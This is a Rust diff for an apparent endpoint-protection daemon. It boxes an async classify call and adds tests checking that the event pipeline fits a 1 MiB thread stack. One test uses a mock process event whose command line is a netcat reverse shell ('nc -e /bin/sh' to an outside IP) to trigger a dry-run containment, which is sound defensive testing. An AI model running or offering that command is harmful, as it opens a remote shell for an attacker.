@@ -1112,7 +1112,7 @@ async fn run_loop_inner<S: EventSource, F: Future<Output = ()> + Send>(
                             let raw_timestamp = raw.timestamp_ns;
                             let id = next_event_id;
                             next_event_id = next_event_id.saturating_add(1);
-                            let classified = analyzer.classify(id, raw).await?;
+                            let classified = Box::pin(analyzer.classify(id, raw)).await?;
                             let info = policy.decide(&classified, None);
                             let body = LogEntryBody {
                                 timestamp: Utc::now(),
@@ -2371,5 +2371,109 @@ mod manual_journal_tests {
         assert_eq!(batch.skips.rate_capped, 1);
         content.clear();
         fs::write(&journal, content).unwrap();
+    }
+}
+
+#[cfg(test)]
+mod stack_regression_tests {
+    use super::*;
+
+    #[test]
+    fn full_pipeline_fits_a_one_mib_thread_stack() {
+        const TEST_STACK_SIZE: usize = 1024 * 1024;
+        let data = tempfile::tempdir().unwrap();
+        init(data.path()).unwrap();
+        let config = PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../config/config.toml");
+        let threats = PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../threats");
+        let options = RunOptions {
+            config,
+            threats,
+            data_dir: data.path().to_path_buf(),
+            debug_all: false,
+            bundle_dir: Some(PathBuf::from("C:/fake-bundle/Browser")),
+            record_events: Some(data.path().join("record.jsonl")),
+            contain_mode: Some(grabe_contain::Mode::DryRun),
+        };
+        let data_path = data.path().to_path_buf();
+        fs::write(
+            data.path().join("manual-actions.jsonl"),
+            format!(
+                "{{\"time\":\"{}\",\"pid\":7,\"action\":\"kill\",\"outcome\":\"dry_run\"}}\n",
+                Utc::now().to_rfc3339()
+            ),
+        )
+        .unwrap();
+
+        std::thread::Builder::new()
+            .name("grabe-small-stack-regression".to_owned())
+            .stack_size(TEST_STACK_SIZE)
+            .spawn(move || {
+                let daemon = start(&options).unwrap();
+                let mut event = RawEvent::new(101, 1, 1000, 1_000_000_000, EventKind::ProcessSpawn);
+                event.set_exe_path("C:/fake-bundle/Browser/firefox.exe");
+                event.set_cmdline("nc -e /bin/sh 203.0.113.9 443");
+                let source = MockSource::from_events(vec![event]);
+                let (_watcher_tx, watcher_rx) = mpsc::channel(1);
+                let runtime = tokio::runtime::Builder::new_current_thread()
+                    .enable_all()
+                    .build()
+                    .unwrap();
+                runtime
+                    .block_on(run_loop(daemon, source, watcher_rx))
+                    .unwrap();
+                let log_path = fs::read_dir(data_path.join("logs"))
+                    .unwrap()
+                    .next()
+                    .unwrap()
+                    .unwrap()
+                    .path();
+                let log = fs::read_to_string(log_path).unwrap();
+                assert!(log.contains("ContainmentAction"));
+            })
+            .unwrap()
+            .join()
+            .expect("pipeline overflowed a 1 MiB stack");
+    }
+
+    #[test]
+    fn reports_stack_related_type_sizes() {
+        let data = tempfile::tempdir().unwrap();
+        init(data.path()).unwrap();
+        let daemon = start(&RunOptions {
+            config: PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../config/config.toml"),
+            threats: PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../../threats"),
+            data_dir: data.path().to_path_buf(),
+            debug_all: false,
+            bundle_dir: None,
+            record_events: None,
+            contain_mode: None,
+        })
+        .unwrap();
+        let (_tx, rx) = mpsc::channel(1);
+        let run_future = run_loop(daemon, MockSource::from_events(Vec::new()), rx);
+        let journal_future = async {
+            let _ = ingest_manual_actions(
+                Path::new("manual-actions.jsonl"),
+                Path::new("manual-actions.offset"),
+            );
+        };
+        println!("size_of::<Daemon>()={}", std::mem::size_of::<Daemon>());
+        println!(
+            "size_of_val(run_loop future)={}",
+            std::mem::size_of_val(&run_future)
+        );
+        println!(
+            "size_of_val(journal ingest future)={}",
+            std::mem::size_of_val(&journal_future)
+        );
+        println!(
+            "size_of::<ContainedSet>()={}",
+            std::mem::size_of::<ContainedSet>()
+        );
+        println!("size_of::<RawEvent>()={}", std::mem::size_of::<RawEvent>());
+        println!(
+            "size_of::<LogRecord>()={}",
+            std::mem::size_of::<LogRecord>()
+        );
     }
 }
